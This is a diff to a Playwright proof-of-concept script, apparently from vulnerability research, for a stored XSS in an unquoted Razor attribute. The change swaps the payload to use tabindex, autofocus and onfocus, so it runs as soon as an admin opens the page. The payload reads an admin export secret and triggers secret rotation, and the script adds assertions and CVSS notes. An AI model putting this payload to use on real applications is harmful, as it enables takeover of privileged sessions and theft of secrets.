@@ -1,0 +1,112 @@
+--- capture-autofocus.cjs
++++ capture-autofocus.cjs
+@@ -30,8 +30,8 @@
+ 
+ function payloadFor(instance) {
+   return [
+-    "x ",
+-    `onmouseover=document.getElementById('status').textContent='XSS_EXECUTED_${instance.id}';`,
++    "x tabindex=0 autofocus ",
++    `onfocus=document.getElementById('status').textContent='XSS_EXECUTED_${instance.id}';`,
+     "setTimeout(()=>fetch('/admin/export').then(r=>r.text()).then(t=>{",
+     "document.getElementById('leak').textContent=t;",
+     "return(fetch('/admin/rotate',{method:'POST'}))",
+@@ -99,6 +99,7 @@
+ 
+   const adminContext = await browser.newContext({ viewport: { width: 1440, height: 900 } });
+   const admin = await adminContext.newPage();
++  await admin.bringToFront();
+   await admin.goto(`${origin}/login?role=admin`, { waitUntil: "networkidle" });
+   await admin.goto(`${origin}/Notes`, { waitUntil: "networkidle" });
+ 
+@@ -107,7 +108,6 @@
+   const safeAttributes = await admin.locator("#safe-target").evaluate((element) =>
+     Object.fromEntries([...element.attributes].map((attribute) => [attribute.name, attribute.value])));
+ 
+-  await admin.hover("#target");
+   await admin.waitForFunction(
+     (id) => document.getElementById("status")?.textContent === `XSS_EXECUTED_${id}`,
+     instance.id,
+@@ -126,6 +126,10 @@
+   const beforeExport = await admin.textContent("#leak");
+   const afterExport = await admin.textContent("#after");
+   const status = await admin.textContent("#status");
++  const focusState = await admin.evaluate(() => ({
++    documentHasFocus: document.hasFocus(),
++    activeElementId: document.activeElement?.id || null,
++  }));
+   await admin.screenshot({
+     path: path.join(evidenceDir, `${instance.id}-03-impact.png`),
+     fullPage: true,
+@@ -136,8 +140,17 @@
+ 
+   const assertions = {
+     lowerPrivilegeDenied: direct.status() === 403 && directBody.includes("403 Forbidden"),
+-    unquotedAttributeSplit: typeof unsafeAttributes.onmouseover === "string" && unsafeAttributes.onmouseover.includes(`XSS_EXECUTED_${instance.id}`),
+-    quotedControlInert: !Object.hasOwn(safeAttributes, "onmouseover"),
++    unquotedAttributeSplit:
++      unsafeAttributes.tabindex === "0" &&
++      Object.hasOwn(unsafeAttributes, "autofocus") &&
++      typeof unsafeAttributes.onfocus === "string" &&
++      unsafeAttributes.onfocus.includes(`XSS_EXECUTED_${instance.id}`),
++    quotedControlInert:
++      !Object.hasOwn(safeAttributes, "tabindex") &&
++      !Object.hasOwn(safeAttributes, "autofocus") &&
++      !Object.hasOwn(safeAttributes, "onfocus"),
++    automaticRenderTrigger:
++      focusState.documentHasFocus === true && focusState.activeElementId === "target",
+     scriptExecuted: status === `XSS_EXECUTED_${instance.id}`,
+     protectedSecretRead: beforeExport === instance.initialSecret,
+     protectedSecretChanged: afterExport === instance.rotatedSecret,
+@@ -157,6 +170,14 @@
+     unsafeAttributes,
+     safeAttributes,
+     status,
++    focusState,
++    triggerMechanism: {
++      navigationOnly: true,
++      hoverSent: false,
++      clickSent: false,
++      syntheticDomEventSent: false,
++      browserMechanism: "HTML autofocus followed by native focus event during active document render",
++    },
+     beforeExport,
+     afterExport,
+     state,
+@@ -238,6 +259,12 @@
+         sourceCommit: "eaa350d1b3433cb72cdc1c80529274914e73374e",
+       },
+       browser: { name: "Chromium", version: browser.version(), headless: true },
++      experiment: {
++        hypothesis: "An attacker-controlled unquoted Razor attribute can inject tabindex, autofocus, and onfocus so the stored XSS executes when a privileged viewer merely renders the active page.",
++        interactionSentAfterVictimNavigation: "none",
++        cvssEffect: "No Base-score change; UI:R remains correct.",
++        reachEffect: "No Reach change; the existing two-instance R4 gate is revalidated.",
++      },
+       processes: children.map(({ instance, child }) => ({ id: instance.id, pid: child.pid, port: instance.port })),
+       instances: [alphaResult, betaResult],
+       crossInstanceControls: { alphaOnBeta, betaOnAlpha, alphaCorrect, betaCorrect },
+@@ -247,11 +274,12 @@
+           "The same unquoted dynamic Razor attribute sequence independently compromised two isolated application processes.",
+           "Each process used different session tokens, secrets, ports, PIDs, note stores, and rotated state.",
+           "Quoted controls stayed inert and reciprocal cross-instance administrator cookies were rejected.",
++          "Navigation to the active administrator page was sufficient: HTML autofocus focused the injected target and the native focus event executed the handler without hover, click, or synthetic DOM-event dispatch.",
+         ],
+         notEstablished: [
+           "One attacker action automatically propagating between instances.",
+           "Tenant-boundary, shared-control-plane, Microsoft-hosted-fleet, or platform-wide compromise.",
+-          "A higher CVSS Base vector than the existing stored-XSS result.",
++          "A higher CVSS Base vector than the existing stored-XSS result; UI:R remains correct because a privileged viewer must render the affected page.",
+         ],
+       },
+       completedAt: new Date().toISOString(),
+@@ -268,6 +296,9 @@
+       `BETA_PID=${children[1].child.pid}`,
+       "ALPHA_QUOTED_CONTROL=PASS",
+       "BETA_QUOTED_CONTROL=PASS",
++      "AUTOFOCUS_RENDER_TRIGGER=PASS",
++      "SYNTHETIC_EVENT_DISPATCH=NONE",
++      "UI_METRIC=UI:R_UNCHANGED",
+       "RECIPROCAL_COOKIE_REJECTION=PASS",
+       "CVSS_CHANGE=NONE",
+       "REACH_CANDIDATE=R4_MULTI_INSTANCE",
